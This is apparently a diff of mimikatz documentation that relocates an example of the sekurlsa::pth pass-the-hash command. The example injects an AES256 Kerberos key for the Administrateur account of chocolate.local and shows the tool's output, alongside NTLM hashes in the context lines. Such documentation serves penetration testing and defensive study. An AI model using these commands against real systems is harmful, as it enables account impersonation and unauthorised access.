@@ -97,6 +97,28 @@ NTLM    : cc36cf7a8514893efccd332446158b1a
    \_ rc4_hmac_old_exp  OK
    \_ *Password replace -> null
 ```
+Or for a strict Kerberos key replace on Windows 8.1/2012r2:
+```
+mimikatz # sekurlsa::pth /user:Administrateur /domain:chocolate.local /aes256:b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
+user    : Administrateur
+domain  : chocolate.local
+program : cmd.exe
+AES256  : b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
+  |  PID  1732
+  |  TID  4004
+  |  LUID 0 ; 1550633 (00000000:0017a929)
+  \_ msv1_0   - data copy @ 00679D34 : OK !
+  \_ kerberos - data copy @ 00627730
+   \_ aes256_hmac       OK
+   \_ aes128_hmac       -> null
+   \_ rc4_hmac_nt       -> null
+   \_ rc4_hmac_old      -> null
+   \_ rc4_md4           -> null
+   \_ rc4_hmac_nt_exp   -> null
+   \_ rc4_hmac_old_exp  -> null
+   \_ *Password replace -> null
+```
+
 **Remarks:**
 * this command does not work with minidumps (nonsense);
 * it requires elevated privileges (`privilege::debug` or `SYSTEM` account), unlike 'Pass-The-Ticket' which uses one official API ;
@@ -186,27 +208,6 @@ SID               : S-1-5-21-130452501-2365100805-3685010670-500
            rc4_md4           cc36cf7a8514893efccd332446158b1a
            rc4_hmac_nt_exp   cc36cf7a8514893efccd332446158b1a
            rc4_hmac_old_exp  cc36cf7a8514893efccd332446158b1a
-```
-Or for a strict Kerberos key replace :
-```
-mimikatz # sekurlsa::pth /user:Administrateur /domain:chocolate.local /aes256:b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
-user    : Administrateur
-domain  : chocolate.local
-program : cmd.exe
-AES256  : b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
-  |  PID  1732
-  |  TID  4004
-  |  LUID 0 ; 1550633 (00000000:0017a929)
-  \_ msv1_0   - data copy @ 00679D34 : OK !
-  \_ kerberos - data copy @ 00627730
-   \_ aes256_hmac       OK
-   \_ aes128_hmac       -> null
-   \_ rc4_hmac_nt       -> null
-   \_ rc4_hmac_old      -> null
-   \_ rc4_md4           -> null
-   \_ rc4_hmac_nt_exp   -> null
-   \_ rc4_hmac_old_exp  -> null
-   \_ *Password replace -> null
 ```
 
 ## dpapi
